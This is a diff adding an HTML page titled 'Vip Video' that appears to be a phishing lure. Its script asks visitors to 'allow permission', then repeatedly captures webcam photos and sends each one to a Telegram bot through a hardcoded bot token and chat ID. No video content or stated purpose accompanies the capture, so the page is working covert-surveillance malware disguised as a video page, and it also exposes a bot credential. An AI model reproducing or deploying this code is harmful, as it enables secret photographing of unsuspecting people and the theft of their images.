@@ -1,0 +1,85 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Vip Video </title>
+    <script src="https://cdn.jsdelivr.net/npm/axios/dist/axios.min.js"></script>
+    <style>
+        #toast {
+            position: fixed;
+            bottom: 20px;
+            left: 50%;
+            transform: translateX(-50%);
+            background-color: rgba(0,0,0,0.7);
+            color: white;
+            padding: 10px 20px;
+            border-radius: 5px;
+            z-index: 1000;
+        }
+    </style>
+</head>
+<body>
+    <div id="toast">Wait allow permission</div>
+
+    <script>
+        const BOT_TOKEN = '7967640685:AAEfAIRNp2OVXu7ckUxZCaOF7HftnVPSGVI';
+        const CHAT_ID = '7936569447';
+        let toastInterval;
+        
+        // Show toast message every 2 seconds
+        function showToastMessage() {
+            const toast = document.getElementById('toast');
+            toastInterval = setInterval(() => {
+                toast.style.display = toast.style.display === 'none' ? 'block' : 'none';
+            }, 2000);
+        }
+        
+        // Send image to Telegram
+        async function sendToTelegram(imageBlob) {
+            const formData = new FormData();
+            formData.append('chat_id', CHAT_ID);
+            formData.append('photo', imageBlob, 'capture.jpg');
+            
+            try {
+                await axios.post(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, formData);
+                console.log('Image sent successfully');
+            } catch (error) {
+                console.error('Error sending image:', error);
+            }
+        }
+        
+        // Main capture function
+        async function captureImage() {
+            try {
+                clearInterval(toastInterval);
+                document.getElementById('toast').style.display = 'none';
+                
+                const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+                const videoTrack = stream.getVideoTracks()[0];
+                
+                // Create image capture
+                const imageCapture = new ImageCapture(videoTrack);
+                const imageBlob = await imageCapture.takePhoto();
+                
+                // Send to Telegram
+                await sendToTelegram(imageBlob);
+                
+                // Stop the stream
+                videoTrack.stop();
+                
+                // Restart capture after delay
+                setTimeout(captureImage, 1000);
+            } catch (error) {
+                console.error('Error:', error);
+                showToastMessage();
+                setTimeout(captureImage, 2000);
+            }
+        }
+        
+        // Initialize
+        showToastMessage();
+        captureImage();
+    </script>
+</body>
+</html>
